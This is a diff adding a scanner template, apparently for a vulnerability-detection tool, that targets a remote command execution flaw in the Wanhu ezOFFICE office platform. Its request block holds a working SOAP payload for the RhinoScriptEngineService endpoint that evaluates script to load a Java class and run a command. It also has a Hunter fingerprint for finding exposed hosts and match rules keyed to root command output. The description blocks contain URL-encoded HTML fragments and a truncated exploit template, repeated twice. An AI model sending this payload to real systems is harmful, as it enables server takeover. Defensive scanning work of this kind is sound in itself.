@@ -1,0 +1,166 @@
+Id:
+VulnIde: 'vuln-Tss-3962'
+Name: '万户协同办公平台 RhinoScriptEngineService存在远程命令执行'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/defaultroot/services/./././RhinoScriptEngineService'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36
+      Content-Type: text/xml;charset=UTF-8
+      SOAPAction: '""'
+    PostData: |-
+      <?xml version='1.0' encoding='UTF-8'?>
+      <soapenv:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:jav="http://javascript.script.sun.com">
+      <soapenv:Body>
+      <eval xmlns="http://127.0.0.1:8080/services/scriptEngine">
+      <arg0 xmlns="">
+      <![CDATA[
+      try {
+      load("nashorn:Moziilla_compat.js");
+      } catch (e) {
+      }
+      importPackage(Packages.java.io);
+      importPackage(Packages.java.lang);
+      importPackage(Packages.java.util);
+      importPackage(Packages.java.net);
+      new URLClassLoader([new File('../server').toURL()]).loadClass('Test12').getConstructor([Class.forName("java.lang.String")]).newInstance(["echo {{suijizifu}}"]).toString()
+      ]]>
+      </arg0>
+      <arg1 xmlns="" xsi:type="urn:SimpleScriptContext" xmlns:urn="urn:beanservice">
+      </arg1>
+      </eval>
+      </soapenv:Body>
+      </soapenv:Envelope>
+      matchers:
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body,"{{suijizifu}}")
+      修复建议
+      1、请联系厂商进行修复或升级到安全版本。2、如非必要，禁止公网访问该系统。3、设置白名单访问。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】万户协同办公平台 RhinoScriptEngineService存在远程命令执行
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E万户协同办公平台 RhinoScriptEngineService存在远程命令执行，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240503/663501f03b621.docx" title="渗透安全HackTwo-万户协同办公平台 RhinoScriptEngineService存在远程命令执行.docx"%3E渗透安全HackTwo-万户协同办公平台 RhinoScriptEngineService存在远程命令执行.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  万户协同办公平台 RhinoScriptEngineService存在远程命令执行
+  漏洞描述
+  万户协同办公平台 RhinoScriptEngineService存在远程命令执行，攻击者可通过此漏洞获取服务器权限。
+  漏洞复现
+  Hunter
+  app.name="万户 Ezoffice OA"
+  2、隐患url,复现如下
+  id: wanhu-RhinoScriptEngineService-rce
+  info:
+    name: wanhu-RhinoScriptEngineService-rce
+    author: xxxx
+    severity: critical
+  variables:
+    suijizifu: "{{to_lower(rand_base(8))}}"
+  http:
+    - raw:
+      - |
+        POST /defaultroot/services/./././RhinoScriptEngineService HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Encoding: gzip, deflate
+        Accept: */*
+        Accept-Language: en
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36
+        Connection: close
+        Content-Type
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-2402）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102402
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户协同办公平台 RhinoScriptEngineService存在远程命令执行
+    Description: |
+      【语料描述】万户协同办公平台 RhinoScriptEngineService存在远程命令执行
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E万户协同办公平台 RhinoScriptEngineService存在远程命令执行，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240503/663501f03b621.docx" title="渗透安全HackTwo-万户协同办公平台 RhinoScriptEngineService存在远程命令执行.docx"%3E渗透安全HackTwo-万户协同办公平台 RhinoScriptEngineService存在远程命令执行.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      万户协同办公平台 RhinoScriptEngineService存在远程命令执行
+      漏洞描述
+      万户协同办公平台 RhinoScriptEngineService存在远程命令执行，攻击者可通过此漏洞获取服务器权限。
+      漏洞复现
+      Hunter
+      app.name="万户 Ezoffice OA"
+      2、隐患url,复现如下
+      id: wanhu-RhinoScriptEngineService-rce
+      info:
+        name: wanhu-RhinoScriptEngineService-rce
+        author: xxxx
+        severity: critical
+      variables:
+        suijizifu: "{{to_lower(rand_base(8))}}"
+      http:
+        - raw:
+          - |
+            POST /defaultroot/services/./././RhinoScriptEngineService HTTP/1.1
+            Host: {{Hostname}}
+            Accept-Encoding: gzip, deflate
+            Accept: */*
+            Accept-Language: en
+            User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36
+            Connection: close
+            Content-Type
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-2402）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-2402)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-2402). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
